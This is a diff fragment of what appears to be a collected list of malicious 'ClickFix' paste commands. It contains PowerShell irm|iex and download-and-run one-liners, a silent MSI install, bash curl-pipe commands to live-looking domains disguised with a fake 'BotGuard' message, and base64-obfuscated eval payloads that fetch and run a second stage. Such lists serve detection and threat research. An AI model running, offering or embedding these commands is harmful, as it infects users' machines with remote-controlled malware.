@@ -10,10 +10,7 @@ cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit
 $p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit
 IRM <URL>\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX
 $f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit
-(irm '<URL>' -UserAgent 'WUA/<WUA_ID>' -Headers @{'X-WUA'='<WUA_ID>'})|iex
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'hy09jzch.bulanimlek.fun/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
-/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'i5tpaofo.berzob.org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
-/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'kzlxnncu.berzob.org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'nggyt5kp.bulanimlek.fun/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 _35fa=21bf0be90a;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC9iZDQ0MGIxNGZmODBiY2RiOWEyNzAzNDdiNDYwNjM1MWI2MTcxNDE3NWE2NWI1MjU4ZTM5ODAxYjgxMGVkMDQyJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"
 _391b=e6ade7;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC9mZTk4MjU2ZWZhMzhiYjE0MGU4OTRmMzQ2NzQzZDVkNzUyZGJlYzZiMTQ4YThkMTg3MDA1ZjlkYTU5ODg2NTkwJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"
